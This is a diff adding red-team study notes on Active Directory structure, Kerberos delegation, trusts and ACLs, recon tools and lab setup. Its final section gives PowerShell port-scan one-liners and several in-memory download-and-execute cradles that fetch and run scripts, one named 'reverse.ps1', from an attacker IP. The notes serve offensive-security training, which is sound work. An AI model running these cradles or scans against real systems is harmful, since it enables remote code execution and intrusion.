@@ -39,9 +39,109 @@
 - Bastion Host: (jump server) configured to withstand attacks, hosts single application eg proxy server and other services limited to reduce threat. conn via SSH/RDP. once remote-conn est with bastion, it acts as jump-server to SSH/RDP with private subnets
 - Automation Server: jenkins/teamcity/bamboo to automate building,testing,deploying
 - Active Directory: manages resources of org (users,shares), provides access rules & relationship between resources, stores info about objects on network and makes available to users and admins. centralized mgmt of all virtual assets in org
-- Forest: is a collection of domains sharing a common schema, GC, and transitive trusts.
-- Domains are administrative boundaries housing security principals. 
-- OUs are logical containers for GPO scoping and administrative delegation. 
-- Groups are collections of security principals used to assign permissions and rights.
+* Forest: single instance of AD, collection of domain controllers that trust each other
+* Domains: containers within scope of forest
+* OUs: logical grouping of users, computers and other resources
+* Groups: Collection of users or other groups - priv/non-priv
+- Active Directory Objects - physical entities that make up organized network
+* Domain Users: user acc allowed to auth machines/servers in domain
+* Domain Groups: assign perms to access resources in any domain
+* Domain Controller: central server that RESPOND to sec auth req & MANAGE users,groups,comp etc. DC contains copy of AD database
+* Global Catalog: specific type of DC that has ro copy of all domain naming context in forest. boosts up searches in domain
+* Data store: stores AD DB info
+* GPO: collection of policies applied to set of user,domain/domain-object etc
+* TGT: ticket used for authentication
+* TGS: ticket used for authorization
+- Kerberos Delegation: app server can act on behalf of user and req the database server
+* Unconstrained Delegation: appsvr req ANY service on ANY server in domain (by-default-enabled in DC)
+* Constrained Delegation: appsrv req SPEC service on SPEC servers
+- Domain Trusts: relation btw two domains/forests for users/services of one access other
+* Parent-child, forest-forest, tree-root trusts types
+* Direction of trust is opp to dir of access. trusted domain to trusting domain is direction of trust and vice versa for access.
+* Trusts usually there between domains of a forest but not btw forests. 
+- Authorization in AD - user security token (checks if user is part of ACL for req obj)
+* security token = user rights, group sid, individual sid - created when domain user logged in
+* each user/sec group accesses any securable obj using SID (security identifier)
+* DACL : discretionary access control list (user/grp allowed or denied access)
+* SACL : system access control list (read/write/delete ops audited for user/grp)
+* Group & Ind SID matched with DACL entries to see if user is explicitly denied access then checks if it is permitted
+
+## Section 1.5 - Technologies exploitation in Red Teaming
+- Web: OWASP Top 10, chaining vulnerabilities
+- Net
+- Cloud: aws, azure, gcp. org on-premise network directly connected to cloud services (door-to-internal network)
+- Physical: cctvs, keypad, wireless inter-video comms, motion-sensors, single/double deadbolts, door-window locks, steel sec doors, remote entry gates
+- Wireless
+* default ssids, passwords, wep, wpa old standards, wpa2 krack vuln, wifi-access points, evil-twin, mitm, packet-sniffing, mac-spoofing
+
+## Section 2.1 - Virtual Env setup and config
+
+## Section 2.2 - Setting up attacker machine
+
+## Section 2.3 - External Red Team Lab setup
+- Ext net
+* Kali, web-server, employee machine
+
+## Section 2.4 - Internal Red Team Lab setup
+- AD Lab setup
+* Domain controller, employee machine, application server
+
+## Section 3.1 - External infra overview
+- web/net related vuln to get initial foothold
+- cyber kill chain: recon, scanning/enum, gain-access, post-exp, persist, remove-footprints
+
+## Section 3.2 - External exposed service exp
+- passive recon
+* whois <target>
+* recon-ng
+- active recon
+* nmap
+- scanning enum
+* Host discovery: 
+Protocols: arp (ip to mac), icmp (ping/control-msgs)
+Tools: netdiscover, arp-scan, nmap -sn
+* Port scan (TCP/UDP)
+* Service Version
+* OS 
+- Vulnerability assessment: identification -> analysis -> risk assessment -> remediation
+* nessus, acunetix, qualys, netsparker, metasploit, amazon inspector
+- vulnerabilities: XSS, SQLi, Command Injection, File Inclusion, Brute force, File upload
+- persistence: user-land, kernel-land,boot-level
+* unix/local/at_persistence (session name is must)
+
+## Section 4.1 - Internal infra overview
+- websrv -> router -> internal net (domain controller, app server, employee system)
+## Section 4.2 - Infra enum
+- internal net mostly compromises of AD env
+- need to find misconfigs
+- builtin powershell via internal net for enum
+* TCP port scan:
+```pwsh
+1..1024 | % {echo ((new-object Net.Sockets.TcpClient).Connect("10.0.0.100",$_)) "Port $_ is open!"} 2>$null
+```
+* Scan ip addresses 10.1.1.1-5 and some specific common TCP ports
+```pwsh
+1..20 | % { $a = $_; write-host "------"; write-host "10.0.0.$a"; 22,53,80,445 | % {echo ((new-object Net.Sockets.TcpClient).Connect("10.1.1.$a",$_)) "Port $_ is open!"} 2>$null}
+```
+- In local env we have 3 machines setup in a domain env: domain-controller, appserver, employee system
+- Powershell lateral movement : powershell remoting and web-based remoting
+- Invoke powershell module (scripts with ext .ps1, .psm1, .psd1)
+```pwsh
+Import-Module <Module_Name.ps1>
+..\<Script_Name>.ps1 (Dot-sourcing script)
+```
+- powershell in-mem download and execute cradle
+```pwsh
+iex (iwr 'http://192.168.2.2/file.ps1')
+$down = [System.NET.WebRequest]::Create("http://192.168.2.2/file.ps1")
+$read = $down.GetResponse()
+IEX([System.IO.StreamReader]($read.GetResponseStream())).ReadToEnd()
+$file=New-Object -ComObject
+Msxml2.XMLHTTP; $file.open('GET','http://192.168.2.2/file.ps1',$false);$file.send();iex $file.responseText
+iex (New-Object Net.WebClient).DownloadString('http://192.168.2.2/reverse.ps1')
+$ie=New-Object -ComObject
+InternetExplorer.Application;$ie.visible=$False;$ie.navigate('http://192.168.2.2/reverse.ps1');sleep 5;$response=$ie.Document.body.innerHTML;$ie.quit();iex $response
+```
+
 
 
